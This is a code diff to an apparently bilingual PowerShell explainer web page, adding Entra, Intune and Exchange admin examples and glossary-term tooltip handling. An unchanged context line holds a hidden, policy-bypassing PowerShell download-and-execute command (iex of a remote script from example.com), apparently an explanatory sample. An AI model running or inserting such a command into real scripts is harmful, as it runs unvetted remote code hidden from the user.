@@ -97,6 +97,19 @@ Update-Apps -LogPfad "C:\\Logs\\updates.txt"` },
 `powershell.exe -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -Command "iex (New-Object Net.WebClient).DownloadString('https://example.com/a.ps1')"` },
     { de: 'Top-5 Programme nach CPU', en: 'Top 5 processes by CPU', code:
 `Get-Process | Sort-Object CPU -Descending | Select-Object -First 5 Name, CPU, Id | Format-Table -AutoSize` },
+    { de: '☁️ Entra-Gruppen auslesen', en: '☁️ Read Entra groups', code:
+`Connect-Entra -Scopes 'GroupMember.Read.All'
+Get-EntraGroup -All | Select-Object Id, DisplayName, MailNickname, Description` },
+    { de: '☁️ Intune: veraltete Geräte finden', en: '☁️ Intune: find stale devices', code:
+`Connect-MgGraph -Scopes 'DeviceManagementManagedDevices.Read.All' -NoWelcome
+$grenze = (Get-Date).AddDays(-60)
+Get-MgDeviceManagementManagedDevice -All |
+    Where-Object { $_.LastSyncDateTime -lt $grenze } |
+    Select-Object DeviceName, UserPrincipalName, OperatingSystem, LastSyncDateTime |
+    Export-Csv -Path "C:\\Reports\\intune-alt.csv" -NoTypeInformation` },
+    { de: '☁️ Postfach-Vollzugriff vergeben', en: '☁️ Grant mailbox full access', code:
+`Connect-ExchangeOnline -UserPrincipalName admin@firma.de
+Add-MailboxPermission -Identity "buchhaltung@firma.de" -User "max@firma.de" -AccessRights FullAccess -AutoMapping $true` },
     { de: 'Registry-Wert setzen', en: 'Set a registry value', code:
 `$pfad = "HKLM:\\SOFTWARE\\Firma\\Einstellungen"
 if (-not (Test-Path $pfad)) {
@@ -329,7 +342,22 @@ Set-ItemProperty -Path $pfad -Name "AutoUpdate" -Value 1` }
       el.classList.toggle('hl', on && i >= a && i <= z);
     });
   }
+  function showTermTip(el) {
+    const r = state.result;
+    const info = r && r.termInfo && r.termInfo[el.dataset.term];
+    if (!info) return;
+    tip.innerHTML = `<div class="tt-label">${esc(state.lang === 'de' ? 'Fachbegriff' : 'Term')}</div><div class="tt-title">${esc(info.term)}</div><div class="tt-desc">${esc(info.text)}</div>`;
+    tip.hidden = false;
+    const b = el.getBoundingClientRect();
+    const tw = tip.offsetWidth, th = tip.offsetHeight;
+    tip.style.left = Math.min(Math.max(8, b.left), window.innerWidth - tw - 8) + 'px';
+    tip.style.top = (b.bottom + 8 + th > window.innerHeight - 8 ? b.top - th - 8 : b.bottom + 8) + 'px';
+  }
+  resultEl.addEventListener('focusin', (e) => { const t = e.target.closest('.term'); if (t) showTermTip(t); });
+  resultEl.addEventListener('focusout', (e) => { if (e.target.closest('.term')) tip.hidden = true; });
   resultEl.addEventListener('mouseover', (e) => {
+    const term = e.target.closest('.term');
+    if (term) { showTermTip(term); return; }
     const tk = e.target.closest('.tk');
     if (tk) { showTip(tk); return; }
     const st = e.target.closest('.step-in[data-from], .step[data-from]');
@@ -337,10 +365,13 @@ Set-ItemProperty -Path $pfad -Name "AutoUpdate" -Value 1` }
   });
   resultEl.addEventListener('mouseout', (e) => {
     if (e.target.closest('.tk')) hideTip();
+    if (e.target.closest('.term')) tip.hidden = true;
     const st = e.target.closest('.step-in[data-from], .step[data-from]');
     if (st && !st.contains(e.relatedTarget)) highlightRange(0, -1, false);
   });
   resultEl.addEventListener('click', (e) => {
+    const term = e.target.closest('.term');
+    if (term) { showTermTip(term); e.stopPropagation(); return; }
     const tk = e.target.closest('.tk');
     if (tk) { showTip(tk); e.stopPropagation(); return; }
     const sc = e.target.closest('.step-code');
@@ -349,7 +380,7 @@ Set-ItemProperty -Path $pfad -Name "AutoUpdate" -Value 1` }
       if (first) { first.scrollIntoView({ block: 'center', behavior: 'smooth' }); highlightRange(+sc.dataset.from, +sc.dataset.to, true); }
     }
   });
-  document.addEventListener('click', (e) => { if (!e.target.closest('.tk')) tip.hidden = true; });
+  document.addEventListener('click', (e) => { if (!e.target.closest('.tk') && !e.target.closest('.term')) tip.hidden = true; });
   window.addEventListener('scroll', () => { tip.hidden = true; }, { passive: true });
 
   /* ---------- Bedienung ---------- */
